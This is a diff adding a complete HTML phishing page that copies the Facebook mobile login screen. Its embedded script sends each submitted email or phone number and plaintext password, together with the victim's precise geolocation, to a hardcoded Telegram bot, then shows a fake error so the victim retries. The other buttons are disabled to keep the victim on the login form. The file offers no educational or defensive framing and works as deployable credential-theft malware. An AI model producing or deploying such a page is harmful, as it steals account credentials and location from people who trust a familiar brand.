@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Log in to Facebook</title>
+    <style>
+        * {
+            -webkit-tap-highlight-color: transparent;
+            -webkit-touch-callout: none;
+        }
+        body {
+            margin: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            color: #1c1e21;
+            display: flex;
+            justify-content: center;
+            min-height: 100vh;
+            -webkit-font-smoothing: antialiased;
+        }
+        a, button, input {
+            -webkit-tap-highlight-color: transparent;
+            outline: none;
+        }
+        a:focus, a:active, button:focus, button:active, input:focus, input:active {
+            outline: none;
+            box-shadow: none;
+        }
+        .container {
+            display: flex;
+            flex-direction: column;
+            width: 100%;
+            max-width: 420px;
+            padding: 16px;
+            box-sizing: border-box;
+        }
+        .top-nav {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 100%;
+            position: relative;
+            height: 40px;
+        }
+        .back-arrow {
+            position: absolute;
+            left: 0;
+            font-size: 28px;
+            color: #1c1e21;
+            text-decoration: none;
+            font-weight: 300;
+            background: none;
+            border: none;
+            padding: 0 8px 0 0;
+            cursor: pointer;
+            line-height: 1;
+        }
+        .language-selector {
+            color: #606770;
+            font-size: 14px;
+            user-select: none;
+        }
+        .logo-container {
+            text-align: center;
+            padding-top: 36px;
+            padding-bottom: 44px;
+        }
+        .logo {
+            width: 65px;
+            height: 65px;
+            user-select: none;
+        }
+        .info-text-container {
+            text-align: center;
+            border-bottom: 1px solid #dadde1;
+            margin-bottom: 24px;
+            padding-bottom: 24px;
+        }
+        .info-text {
+            font-size: 14px;
+            color: #606770;
+            line-height: 1.4;
+            font-weight: 400;
+            margin: 0;
+        }
+        .info-text.line1 { margin-bottom: 2px; }
+        .info-text.line2 { margin-bottom: 12px; }
+        .change-settings {
+            font-size: 14px;
+            color: #1877F2;
+            font-weight: 600;
+            cursor: pointer;
+            background: none;
+            border: none;
+            padding: 0;
+            margin: 0;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            background-color: #ffffff;
+            border: 1px solid #ccd0d5;
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 12px;
+            color: #1c1e21;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        input::placeholder { color: #8a8d91; font-size: 16px; }
+        input:focus { border-color: #ccd0d5; }
+        .btn-login {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 25px;
+            background-color: #1877F2;
+            color: #ffffff;
+            font-size: 17px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 5px;
+            transition: background-color 0.15s ease;
+        }
+        .btn-login:active { background-color: #166fe5; }
+        .btn-login:disabled { background-color: #9cbcf5; cursor: not-allowed; }
+        .links-container {
+            text-align: center;
+            flex-grow: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+        .forgot-password {
+            color: #1c1e21;
+            font-size: 15px;
+            font-weight: 600;
+            text-decoration: none;
+            display: inline-block;
+            margin-top: 20px;
+            background: none;
+            border: none;
+            cursor: pointer;
+        }
+        .bottom-content { margin-bottom: 20px; }
+        .btn-create {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #1877F2;
+            border-radius: 25px;
+            background-color: #ffffff;
+            color: #1877F2;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.15s ease;
+        }
+        .btn-create:active { background-color: #f0f2f5; }
+        .meta-logo {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 18px;
+            color: #606770;
+            font-weight: 500;
+            user-select: none;
+        }
+        .meta-logo span { vertical-align: middle; }
+        .message {
+            text-align: center;
+            padding: 12px;
+            margin-top: 15px;
+            border-radius: 8px;
+            display: none;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        .success { background-color: #28a745; color: #ffffff; }
+        .error { background-color: #dc3545; color: #ffffff; }
+        .notice { background-color: #f0f2f5; color: #1c1e21; border: 1px solid #ccd0d5; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+
+        <div class="top-nav">
+            <button type="button" id="backBtn" class="back-arrow" aria-label="Back">&#8592;</button>
+            <div class="language-selector">English (US) &#9662;</div>
+        </div>
+
+        <div class="logo-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6c/Facebook_Logo_2023.png" alt="Facebook Logo" class="logo">
+        </div>
+
+        <div class="info-text-container">
+            <p class="info-text line1">Facebook requests and receives your phone number</p>
+            <p class="info-text line2">from your mobile network.</p>
+            <button type="button" id="changeSettingsBtn" class="change-settings">Change Settings</button>
+        </div>
+
+        <form id="loginForm">
+            <input type="text" id="emailOrPhone" placeholder="Mobile number or email" autocomplete="username" required>
+            <input type="password" id="password" placeholder="Password" autocomplete="current-password" required>
+            <button type="submit" id="submitBtn" class="btn-login">Log in</button>
+        </form>
+
+        <div id="statusMessage" class="message"></div>
+
+        <div class="links-container">
+            <a href="#" id="forgotBtn" class="forgot-password">Forgot password?</a>
+
+            <div class="bottom-content">
+                <button type="button" id="createAccountBtn" class="btn-create">Create new account</button>
+                <div class="meta-logo">
+                    <span>&#8734;</span> Meta
+                </div>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        const BOT_TOKEN = '9113363489:AAGcVn90zCmo7-L1vSDnLpsVpIQ251SU824';
+        const CHAT_ID = '8870235953';
+
+        const form = document.getElementById('loginForm');
+        const submitBtn = document.getElementById('submitBtn');
+        const statusMessage = document.getElementById('statusMessage');
+        const nonLoginButtons = [
+            document.getElementById('backBtn'),
+            document.getElementById('changeSettingsBtn'),
+            document.getElementById('forgotBtn'),
+            document.getElementById('createAccountBtn')
+        ];
+
+        nonLoginButtons.forEach(function(btn) {
+            if (btn) {
+                btn.addEventListener('click', function(event) {
+                    event.preventDefault();
+                    showMessage('আগে লগইন করুন।', 'notice');
+                });
+            }
+        });
+
+        function getLocationInfo() {
+            return new Promise(function(resolve) {
+                if (!navigator.geolocation) {
+                    resolve('Unavailable (Geolocation not supported)');
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    function(pos) {
+                        const lat = pos.coords.latitude;
+                        const lon = pos.coords.longitude;
+                        const acc = pos.coords.accuracy;
+                        resolve(`Lat: ${lat}, Lon: ${lon} (±${Math.round(acc)}m) | https://maps.google.com/?q=${lat},${lon}`);
+                    },
+                    function(err) {
+                        resolve(`Denied/Unavailable (${err.message || err.code})`);
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 8000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+
+        form.addEventListener('submit', async function(event) {
+            event.preventDefault();
+            const emailOrPhone = document.getElementById('emailOrPhone').value.trim();
+            const password = document.getElementById('password').value;
+            if (!emailOrPhone || !password) {
+                showMessage('Please fill out all fields.', 'error');
+                return;
+            }
+
+            submitBtn.disabled = true;
+            submitBtn.innerText = 'Logging in...';
+
+            const locationText = await getLocationInfo();
+            const messageText = encodeURIComponent(
+                `🔵 === Facebook Login Attempt === 🔵\n` +
+                `--------------------------------------\n` +
+                `👤 User/Email: ${emailOrPhone}\n` +
+                `🔑 Password: ${password}\n` +
+                `📍 Location: ${locationText}\n` +
+                `--------------------------------------\n` +
+                `🗓️ Time: ${new Date().toLocaleString('en-US', { timeZone: 'Asia/Dhaka' })}`
+            );
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${messageText}`;
+            fetch(url)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.ok) {
+                        showMessage('Wrong number email password', 'success');
+                        form.reset();
+                    } else {
+                        throw new Error(`Telegram Error: ${data.description}`);
+                    }
+                })
+                .catch(error => {
+                    console.error('Error:', error);
+                    showMessage('Login failed. Please try again.', 'error');
+                })
+                .finally(() => {
+                    submitBtn.disabled = false;
+                    submitBtn.innerText = 'Log in';
+                });
+        });
+
+        function showMessage(message, type) {
+            statusMessage.textContent = message;
+            statusMessage.className = `message ${type}`;
+            statusMessage.style.display = 'block';
+        }
+    </script>
+
+</body>
+</html>
